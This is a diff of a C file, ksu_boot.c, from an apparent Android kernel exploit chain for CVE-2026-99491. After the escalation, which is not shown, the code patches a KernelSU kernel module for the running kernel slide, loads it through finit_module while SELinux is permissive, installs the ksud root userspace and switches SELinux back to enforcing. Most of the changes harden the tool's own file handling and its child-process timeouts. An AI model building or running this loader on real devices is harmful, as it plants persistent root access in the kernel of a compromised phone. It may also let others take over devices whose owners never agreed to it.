@@ -2,7 +2,7 @@
  * ksu_boot.c - KernelSU bootstrap for the CVE-2026-99491 branch endgames.
  *
  * The caller already holds uid 0 + full caps and a permissive SELinux
- * window (the mode's own escalation).  This file extracts kernelsu.ko and
+ * window (the exploit's escalation).  This file extracts kernelsu.ko and
  * ksud from the installed KernelSU manager, patches the module for the
  * running slide with ko_patch_cli, loads it with the profile's
  * finit_module arguments, installs the ksud userspace and restores
@@ -86,26 +86,29 @@ static long ksu_now_ms(void)
 
 static int write_text_file(const char *path, const char *s)
 {
-    int f = open(path, O_WRONLY);
+    int f = open(path, O_WRONLY | O_CLOEXEC);
     ssize_t n;
+    size_t len = strlen(s);
 
     if (f < 0)
         return -1;
-    n = write(f, s, strlen(s));
+    n = write(f, s, len);
     close(f);
-    return n == (ssize_t)strlen(s) ? 0 : -1;
+    return n == (ssize_t)len ? 0 : -1;
 }
 
 static int copy_file(const char *src, const char *dst, mode_t mode)
 {
     char buf[65536];
-    int in = open(src, O_RDONLY);
+    int in = open(src, O_RDONLY | O_CLOEXEC | O_NOFOLLOW);
     int out;
     ssize_t n;
+    int ok = 0;
 
     if (in < 0)
         return -1;
-    out = open(dst, O_WRONLY | O_CREAT | O_TRUNC, mode);
+    out = open(dst, O_WRONLY | O_CREAT | O_EXCL | O_NOFOLLOW | O_CLOEXEC,
+               mode);
     if (out < 0) {
         close(in);
         return -1;
@@ -117,17 +120,26 @@ static int copy_file(const char *src, const char *dst, mode_t mode)
             if (w <= 0) {
                 close(in);
                 close(out);
+                unlink(dst);
                 return -1;
             }
             p += w;
             n -= w;
         }
     }
-    close(in);
-    close(out);
     if (n < 0)
+        goto out_close;
+    if (fchmod(out, mode) != 0)
+        goto out_close;
+    ok = 1;
+out_close:
+    if (close(out) != 0)
+        ok = 0;
+    close(in);
+    if (!ok) {
+        unlink(dst);
         return -1;
-    (void)chmod(dst, mode);
+    }
     return 0;
 }
 
@@ -139,7 +151,8 @@ static int run_capture(char *const av[], char *out, size_t cap,
     pid_t p;
     size_t used = 0;
     long deadline;
-    int st = 0, timed_out = 0;
+    int st = 0, timed_out = 0, exited = 0, eof = 0;
+    char drain[1024];
 
     if (cap)
         out[0] = 0;
@@ -161,10 +174,11 @@ static int run_capture(char *const av[], char *out, size_t cap,
     }
     close(pfd[1]);
     deadline = ksu_now_ms() + timeout_ms;
-    while (cap > 1 && used + 1 < cap) {
+    while (!eof) {
         struct pollfd pf;
         long left = deadline - ksu_now_ms();
         ssize_t n;
+        int pr;
 
         if (left <= 0) {
             timed_out = 1;
@@ -173,17 +187,64 @@ static int run_capture(char *const av[], char *out, size_t cap,
         pf.fd = pfd[0];
         pf.events = POLLIN;
         pf.revents = 0;
-        if (poll(&pf, 1, (int)(left > 1000 ? 1000 : left)) <= 0)
-            continue;
-        n = read(pfd[0], out + used, cap - used - 1);
-        if (n <= 0)
+        pr = poll(&pf, 1, (int)(left > 1000 ? 1000 : left));
+        if (pr < 0) {
+            if (errno == EINTR)
+                continue;
             break;
-        used += (size_t)n;
+        }
+        if (pr == 0)
+            continue;
+        if (used + 1 < cap) {
+            n = read(pfd[0], out + used, cap - used - 1);
+            if (n > 0) {
+                used += (size_t)n;
+                continue;
+            }
+        } else {
+            /* Output buffer is full: keep draining until EOF or the
+             * deadline so a chatty child cannot bypass the timeout. */
+            n = read(pfd[0], drain, sizeof(drain));
+            if (n > 0)
+                continue;
+        }
+        if (n == 0) {
+            eof = 1;
+            break;
+        }
+        if (errno == EINTR || errno == EAGAIN || errno == EWOULDBLOCK)
+            continue;
+        break;
     }
     close(pfd[0]);
-    if (timed_out)
+    /* Bound the wait for the child by the same deadline even after EOF. */
+    while (!exited) {
+        pid_t w = waitpid(p, &st, WNOHANG);
+        long left;
+
+        if (w == p) {
+            exited = 1;
+            break;
+        }
+        if (w < 0) {
+            if (errno == EINTR)
+                continue;
+            break;
+        }
+        left = deadline - ksu_now_ms();
+        if (left <= 0) {
+            timed_out = 1;
+            break;
+        }
+        if (left > 1000)
+            left = 1000;
+        usleep((useconds_t)left * 1000);
+    }
+    if (!exited) {
         kill(p, SIGKILL);
-    waitpid(p, &st, 0);
+        while (waitpid(p, &st, 0) < 0 && errno == EINTR)
+            ;
+    }
     if (cap)
         out[used < cap ? used : cap - 1] = 0;
     if (timed_out)
@@ -243,13 +304,6 @@ static int read_int_file(const char *path)
         return -1;
     b[n] = 0;
     return atoi(b);
-}
-
-static long file_size(const char *path)
-{
-    struct stat st;
-
-    return stat(path, &st) == 0 ? (long)st.st_size : -1;
 }
 
 /* --- native PackageManager request (libbinder_ndk, fail-closed) ------- */
@@ -1022,7 +1076,60 @@ static int ksu_cache_manager(struct ksu_cache *c)
     return 0;
 }
 
-static void ksu_cache_paths(struct ksu_cache *c)
+static int ksu_cache_file_ok(const char *path, int need_exec)
+{
+    struct stat st;
+
+    if (lstat(path, &st) != 0)
+        return 0;
+    if (!S_ISREG(st.st_mode))
+        return 0;
+    if (st.st_uid != geteuid())
+        return 0;
+    if (st.st_mode & 0022)
+        return 0;
+    if (st.st_size <= 0)
+        return 0;
+    if (need_exec && access(path, X_OK) != 0)
+        return 0;
+    return 1;
+}
+
+static int ksu_cache_prepare_dir(struct ksu_cache *c)
+{
+    struct stat st;
+
+    if (lstat(c->dir, &st) != 0) {
+        if (mkdir(c->dir, 0700) != 0 && errno != EEXIST)
+            return -EACCES;
+        if (lstat(c->dir, &st) != 0)
+            return -EACCES;
+    }
+    if (!S_ISDIR(st.st_mode))
+        return -EACCES;
+    if (st.st_uid != geteuid()) {
+        /* Root must not trust a cache directory left by another uid.
+         * Remove only the known cache entries and recreate it; any
+         * unexpected entry makes rmdir fail (fail closed). */
+        if (geteuid() != 0)
+            return -EACCES;
+        unlink(c->key_path);
+        unlink(c->ksud);
+        unlink(c->ko);
+        if (rmdir(c->dir) != 0)
+            return -EACCES;
+        if (mkdir(c->dir, 0700) != 0)
+            return -EACCES;
+        if (lstat(c->dir, &st) != 0 || !S_ISDIR(st.st_mode) ||
+            st.st_uid != geteuid())
+            return -EACCES;
+    }
+    if (chmod(c->dir, 0700) != 0)
+        return -EACCES;
+    return 0;
+}
+
+static int ksu_cache_paths(struct ksu_cache *c)
 {
     char ko_name[96];
 
@@ -1032,8 +1139,7 @@ static void ksu_cache_paths(struct ksu_cache *c)
              c->prof->ksu_ksud_name);
     snprintf(c->ko, sizeof(c->ko), "%s/%s", c->dir, ko_name);
     snprintf(c->key_path, sizeof(c->key_path), "%s/key", c->dir);
-    mkdir(c->dir, 0755);
-    (void)chmod(c->dir, 0777);
+    return ksu_cache_prepare_dir(c);
 }
 
 static void ksu_cache_key(struct ksu_cache *c)
@@ -1068,15 +1174,29 @@ static void ksu_cache_key(struct ksu_cache *c)
 static int ksu_cache_match(const struct ksu_cache *c)
 {
     char saved[512] = "";
-    FILE *f = fopen(c->key_path, "r");
+    struct stat st;
+    int fd;
+    ssize_t n;
 
-    if (f) {
-        if (fgets(saved, sizeof(saved), f))
-            saved[strcspn(saved, "\r\n")] = 0;
-        fclose(f);
+    if (!ksu_cache_file_ok(c->key_path, 0) ||
+        !ksu_cache_file_ok(c->ko, 0) ||
+        !ksu_cache_file_ok(c->ksud, 1))
+        return 0;
+    fd = open(c->key_path, O_RDONLY | O_NOFOLLOW | O_CLOEXEC);
+    if (fd < 0)
+        return 0;
+    if (fstat(fd, &st) != 0 || !S_ISREG(st.st_mode) ||
+        st.st_uid != geteuid() || st.st_size <= 0) {
+        close(fd);
+        return 0;
     }
-    return !strcmp(saved, c->key) && file_size(c->ko) > 0 &&
-           access(c->ksud, X_OK) == 0;
+    n = read(fd, saved, sizeof(saved) - 1);
+    close(fd);
+    if (n <= 0)
+        return 0;
+    saved[n] = 0;
+    saved[strcspn(saved, "\r\n")] = 0;
+    return !strcmp(saved, c->key);
 }
 
 static int ksu_cache_lib(const struct ksu_cache *c, char *lib, size_t size)
@@ -1105,18 +1225,28 @@ static int ksu_cache_lib(const struct ksu_cache *c, char *lib, size_t size)
 static int ksu_cache_store_key(const struct ksu_cache *c)
 {
     char tmp[224];
-    FILE *f;
-    int ok;
+    int fd, ok = 0;
+    size_t len = strlen(c->key);
+    ssize_t n;
 
-    snprintf(tmp, sizeof(tmp), "%s.tmp", c->key_path);
-    f = fopen(tmp, "w");
-    if (!f)
+    snprintf(tmp, sizeof(tmp), "%s/key.XXXXXX", c->dir);
+    fd = mkstemp(tmp);
+    if (fd < 0)
         return -EIO;
-    ok = fprintf(f, "%s\n", c->key) > 0;
-    if (fclose(f) != 0)
+    if (fchmod(fd, 0600) != 0) {
+        close(fd);
+        unlink(tmp);
+        return -EIO;
+    }
+    n = write(fd, c->key, len);
+    if (n == (ssize_t)len && write(fd, "\n", 1) == 1)
+        ok = 1;
+    if (close(fd) != 0)
         ok = 0;
-    if (ok && rename(tmp, c->key_path) == 0)
+    if (ok && rename(tmp, c->key_path) == 0) {
+        (void)chmod(c->key_path, 0600);
         return 0;
+    }
     unlink(tmp);
     return -EIO;
 }
@@ -1134,8 +1264,14 @@ static int ksu_cache_extract(struct ksu_cache *c)
         return err;
     }
     printf("[ksu] cache miss manager=%s ver=%s\n", c->mgr, c->ver);
+    unlink(c->ksud);
     if (copy_file(lib, c->ksud, 0755)) {
         printf("[-] ksu: cannot copy %s\n", lib);
+        return -EACCES;
+    }
+    if (!ksu_cache_file_ok(c->ksud, 1)) {
+        printf("[-] ksu: staged ksud failed validation\n");
+        unlink(c->ksud);
         return -EACCES;
     }
     unlink(c->ko);
@@ -1148,7 +1284,8 @@ static int ksu_cache_extract(struct ksu_cache *c)
     av[4] = c->ko;
     av[5] = NULL;
     printf("[ksu] extract %s (%s)\n", mod, c->apk);
-    if (run_capture(av, out, sizeof(out), 30000) || file_size(c->ko) <= 0) {
+    if (run_capture(av, out, sizeof(out), 30000) ||
+        !ksu_cache_file_ok(c->ko, 0)) {
         printf("[-] ksu: ksud extract failed: %s\n", out);
         unlink(c->ko);
         return -EIO;
@@ -1185,29 +1322,12 @@ static int ksu_cache_init(struct ksu_cache *c)
         printf("[-] ksu: no installed manager\n");
         return err;
     }
-    ksu_cache_paths(c);
-    ksu_cache_key(c);
-    return 0;
-}
-
-static int ksu_link_or_copy(const char *src, const char *dst, mode_t mode)
-{
-    unlink(dst);
-    if (link(src, dst) == 0)
-        return 0;
-    return copy_file(src, dst, mode);
-}
-
-static int ksu_stage_ksud(const struct ksu_cache *c, const char *work)
-{
-    char ksud[224];
-
-    snprintf(ksud, sizeof(ksud), "%s/%s", work,
-             c->prof->ksu_ksud_name);
-    if (ksu_link_or_copy(c->ksud, ksud, 0755)) {
-        printf("[-] ksu: cannot stage ksud\n");
-        return -EIO;
+    err = ksu_cache_paths(c);
+    if (err) {
+        printf("[-] ksu: cache directory is not private/owned\n");
+        return err;
     }
+    ksu_cache_key(c);
     return 0;
 }
 
@@ -1224,7 +1344,8 @@ int ksu_cache_prepare(const struct cve99491_profile *prof)
 
 static int ksu_load_module_at(const struct cve99491_profile *prof,
                               const char *work, unsigned long long slide,
-                              const char *syms)
+                              const char *syms, char *ksud_out,
+                              size_t ksud_cap)
 {
     struct ksu_cache c = { .prof = prof, .work = work };
     char patched[224], sslide[32];
@@ -1238,10 +1359,14 @@ static int ksu_load_module_at(const struct cve99491_profile *prof,
     err = ksu_cache_ensure(&c);
     if (err)
         return err;
-    err = ksu_stage_ksud(&c, work);
-    if (err)
-        return err;
-    snprintf(patched, sizeof(patched), "%s/ksu-patched.ko", work);
+    if (!ksu_cache_file_ok(c.ksud, 1)) {
+        printf("[-] ksu: cache ksud failed validation\n");
+        return -EACCES;
+    }
+    if (ksud_out && ksud_cap)
+        snprintf(ksud_out, ksud_cap, "%s", c.ksud);
+    snprintf(patched, sizeof(patched), "%s/ksu-patched.ko", c.dir);
+    unlink(patched);
     snprintf(sslide, sizeof(sslide), "%#llx", slide);
     pav[0] = (char *)"ko_patch";
     pav[1] = c.ko;
@@ -1251,13 +1376,24 @@ static int ksu_load_module_at(const struct cve99491_profile *prof,
     pav[5] = c.rel;
     pav[6] = NULL;
     printf("[ksu] ko_patch slide=%s release=%s\n", sslide, c.rel);
-    if (ko_patch_cli(6, pav) || file_size(patched) <= 0) {
+    if (ko_patch_cli(6, pav) || !ksu_cache_file_ok(patched, 0)) {
         printf("[-] ksu: ko_patch failed\n");
+        unlink(patched);
         return -EIO;
     }
-    fd = open(patched, O_RDONLY | O_CLOEXEC);
+    fd = open(patched, O_RDONLY | O_NOFOLLOW | O_CLOEXEC);
     if (fd < 0)
         return -errno;
+    {
+        struct stat pst;
+
+        if (fstat(fd, &pst) != 0 || !S_ISREG(pst.st_mode) ||
+            pst.st_uid != geteuid()) {
+            close(fd);
+            printf("[-] ksu: patched module failed validation\n");
+            return -EACCES;
+        }
+    }
     errno = 0;
     rc = syscall(SYS_finit_module, fd, KSU_ALLOW_SHELL_ARGS, 0);
     err = errno;
@@ -1269,7 +1405,7 @@ static int ksu_load_module_at(const struct cve99491_profile *prof,
 /* Install the ksud userspace while still permissive and uid 0. */
 static int ksu_install_userspace(const struct cve99491_profile *prof,
                                  const struct ksu_features *feat,
-                                 const char *work)
+                                 const char *ksud_src)
 {
     char cmd[1536], out[512], src[512];
     char qsrc[1024], qksud[1024], qbin[1024], qmods[1024];
@@ -1277,7 +1413,11 @@ static int ksu_install_userspace(const struct cve99491_profile *prof,
     int su_compat = feat ? (feat->su_compat ? 1 : 0) : 1;
     int adb_only = feat ? (feat->shell_adb_only ? 1 : 0) : 0;
 
-    snprintf(src, sizeof(src), "%s/%s", work, prof->ksu_ksud_name);
+    if (!ksu_cache_file_ok(ksud_src, 1)) {
+        printf("[-] ksu: ksud source failed validation\n");
+        return 1;
+    }
+    snprintf(src, sizeof(src), "%s", ksud_src);
     if (sh_quote(src, qsrc, sizeof(qsrc)) != 0 ||
         sh_quote(prof->ksu_ksud_path, qksud, sizeof(qksud)) != 0 ||
         sh_quote(prof->ksu_ksu_bin_dir, qbin, sizeof(qbin)) != 0 ||
@@ -1339,35 +1479,12 @@ static int ksu_install_userspace(const struct cve99491_profile *prof,
     return fails;
 }
 
-int ksu_load_main(const struct cve99491_profile *prof)
-{
-    const char *sv = getenv("CVE99491_SLIDE");
-    const char *syms = getenv("CVE99491_SYMS");
-    const char *su = getenv("CVE99491_KSU_SU_COMPAT");
-    const char *adb = getenv("CVE99491_KSU_SHELL_ADB_ONLY");
-    struct ksu_features feat = {
-        .su_compat = (su && *su) ? !!atoi(su) : 1,
-        .shell_adb_only = (adb && *adb) ? !!atoi(adb) : 0,
-    };
-    unsigned long long slide = sv ? strtoull(sv, NULL, 0) : 0;
-    int rc = ksu_boot_inline(prof, &feat, slide, syms);
-
-    /* This forked child is the process whose stdout adb captures; emit the
-     * matrix marker here as well as in the parent, so a parent-side stdout
-     * loss cannot hide a successful no-tracefs loader. */
-    if (rc == 0) {
-        printf("[+] ksu ready\n");
-        fflush(stdout);
-    }
-    return rc == 0 ? 0 : 1;
-}
-
 int ksu_boot_inline(const struct cve99491_profile *prof,
                     const struct ksu_features *feat,
                     unsigned long long slide, const char *syms_path)
 {
-    int fails;
-    char defsyms[512];
+    int fails, erc;
+    char defsyms[512], ksud_path[224] = "";
 
     if (!syms_path || !*syms_path) {
         ksu_default_syms(prof, defsyms, sizeof defsyms);
@@ -1378,16 +1495,26 @@ int ksu_boot_inline(const struct cve99491_profile *prof,
         printf("[-] ksu: SELinux is not permissive\n");
         return -1;
     }
-    if (ksu_load_module_at(prof, prof->ksu_workdir, slide, syms_path) != 0 ||
+    if (ksu_load_module_at(prof, prof->ksu_workdir, slide, syms_path,
+                           ksud_path, sizeof(ksud_path)) != 0 ||
         !module_live(prof)) {
-        write_text_file("/sys/fs/selinux/enforce", "1");
-        printf("[-] ksu: module load failed, enforce=%d\n",
-               read_int_file("/sys/fs/selinux/enforce"));
+        erc = write_text_file("/sys/fs/selinux/enforce", "1");
+        printf("[-] ksu: module load failed, enforce=%d%s\n",
+               read_int_file("/sys/fs/selinux/enforce"),
+               erc ? " (restore write failed)" : "");
         return -1;
     }
-    fails = ksu_install_userspace(prof, feat, prof->ksu_workdir);
-    write_text_file("/sys/fs/selinux/enforce", "1");
+    fails = ksu_install_userspace(prof, feat, ksud_path);
+    erc = write_text_file("/sys/fs/selinux/enforce", "1");
     printf("[ksu] module live, userspace failures=%d enforce=%d\n", fails,
            read_int_file("/sys/fs/selinux/enforce"));
+    if (erc != 0) {
+        printf("[-] ksu: enforce restore write failed\n");
+        return -1;
+    }
+    if (read_int_file("/sys/fs/selinux/enforce") != 1) {
+        printf("[-] ksu: enforce not restored\n");
+        return -1;
+    }
     return fails == 0 ? 0 : -1;
 }
